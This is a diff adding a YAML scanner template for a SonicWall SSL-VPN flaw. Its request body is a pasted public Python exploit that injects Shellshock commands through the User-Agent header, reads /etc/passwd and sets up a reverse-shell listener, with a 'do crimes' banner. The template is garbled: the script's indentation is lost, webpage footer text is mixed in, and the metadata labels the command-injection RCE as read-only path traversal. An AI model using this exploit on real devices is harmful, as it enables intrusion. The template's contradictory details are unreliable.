@@ -1,0 +1,172 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3049
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /cgi-bin/jarrewrite.sh
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: |-
+      import requests
+      import sys
+      import telnetlib
+      import socket
+      from threading import Thread
+      from requests.packages.urllib3.exceptions import InsecureRequestWarning
+      requests.packages.urllib3.disable_warnings(InsecureRequestWarning)
+      import time
+
+      def banner():
+      print """
+
+      88                                      88
+      ""                                      88
+      88
+      8b       d8  88  ,adPPYba,  88       88  ,adPPYYba,  88
+      `8b     d8'  88  I8[    ""  88       88  ""     `Y8  88
+      `8b   d8'   88   `"Y8ba,   88       88  ,adPPPPP88  88
+      `8b,d8'    88  aa    ]8I  "8a,   ,a88  88,    ,88  88
+      "8"      88  `"YbbdP"'   `"YbbdP'Y8  `"8bbdP"Y8  88
+
+
+
+      88
+      88
+      88
+      ,adPPYb,88   ,adPPYba,    ,adPPYba,   8b,dPPYba,
+      a8"    `Y88  a8"     "8a  a8"     "8a  88P'   "Y8
+      8b       88  8b       d8  8b       d8  88
+      "8a,   ,d88  "8a,   ,a8"  "8a,   ,a8"  88
+      `"8bbdP"Y8   `"YbbdP"'    `"YbbdP"'   88
+      SonicWall SSL-VPN Appliance Remote Exploit
+      Public Release (Jan 2021). Author: Darren Martyn. Credit
+      goes to Phineas Fisher for this. Stay inside, do crimes.
+      """
+
+      def handler(lp): # handler borrowed from Stephen Seeley.
+      print "(+) starting handler on port %d" %(lp)
+      t = telnetlib.Telnet()
+      s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+      s.bind(("0.0.0.0", lp))
+      s.listen(1)
+      conn, addr = s.accept()
+      print "(+) connection from %s" %(addr[0])
+      t.sock = conn
+      print "(+) pop thy shell!"
+      t.interact()
+
+      def execute_command(target, command):
+      url = target + "/cgi-bin/jarrewrite.sh"
+      headers = {"User-Agent": "() { :; }; echo ; /bin/bash -c '%s'" %(command)}
+      r = requests.get(url=url, headers=headers, verify=False)
+      return r.text
+
+      def check_exploitable(target):
+      print "(+) Testing %s for pwnability..." %(target)
+      output = execute_command(target=target, command="cat /etc/passwd")
+      if "root:" in output:
+      print "(*) We can continue, time to wreck this shit."
+      return True
+      else:
+      return False
+
+      def pop_reverse_shell(target, cb_host, cb_port):
+      print "(+) Sending callback to %s:%s" %(cb_host, cb_port)
+      backconnect = "cat /etc/passwd"
+      execute_command(target=target, command=backconnect)
+
+      def hack_the_planet(target, cb_host, cb_port):
+      if check_exploitable(target) == True:
+      pass
+      else:
+      sys.exit("(-) Target not exploitable...")
+      handlerthr = Thread(target=handler, args=(int(cb_port),))
+      handlerthr.start()
+      pop_reverse_shell(target=target, cb_host=cb_host, cb_port=cb_port)
+
+      def main(args):
+      banner()
+      if len(args) != 4:
+      sys.exit("use: %s https://some-vpn.lol:8090 hacke.rs 1337" %(args[0]))
+      hack_the_planet(target=args[1], cb_host=args[2], cb_port=args[3])
+
+      if __name__ == "__main__":
+      main(args=sys.argv)
+
+
+      ref：
+
+
+      https://forum.ywhack.com/thread-115031-1-1.html
+
+      https://darrenmartyn.ie/2021/01/24/visualdoor-sonicwall-ssl-vpn-exploit/
+
+      https://github.com/darrenmartyn/visualdoor
+
+
+      Edge Security文库 all right reserved，powered by GitbookFile Modify:
+      2021-05-22 00:14:38
+    AdditionalParams: ""
+    Remark: 探测请求：路径穿越/文件读取读取特征文件（只读）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:
+      :0:0:
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - rce
+  - path-traversal
+  - auth-bypass
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: SonicWall SSL-VPN 未授权RCE漏洞
+    Description: |-
+      (body="login_box_sonicwall" header="SonicWALL SSL-VPN Web Server") && body="SSL-VPN"
+      路径穿越/文件读取读取特征文件（etc/passwd），响应命中文件内容特征即判定；只读探测。
+      open_basedir/反代规范化/接口需鉴权时漏报；软 404 由内容特征兜底。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；限制可读目录；最小权限运行。
+    AffectedProducts: (body="login_box_sonicwall" header="SonicWALL SSL-VPN Web Server") && body="SSL-VPN"
+  en:
+    Name: SonicWall Arbitrary File Read
+    Description: |-
+      Path traversal reading a signature file (etc/passwd); file-content signatures confirm it. Read-only.
+      Misses with open_basedir, proxy normalization, or authenticated endpoints.
+    Solution: Whitelist-validate and normalize file path parameters (reject `..`); restrict readable directories; run with least privilege.
+    AffectedProducts: SonicWall
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
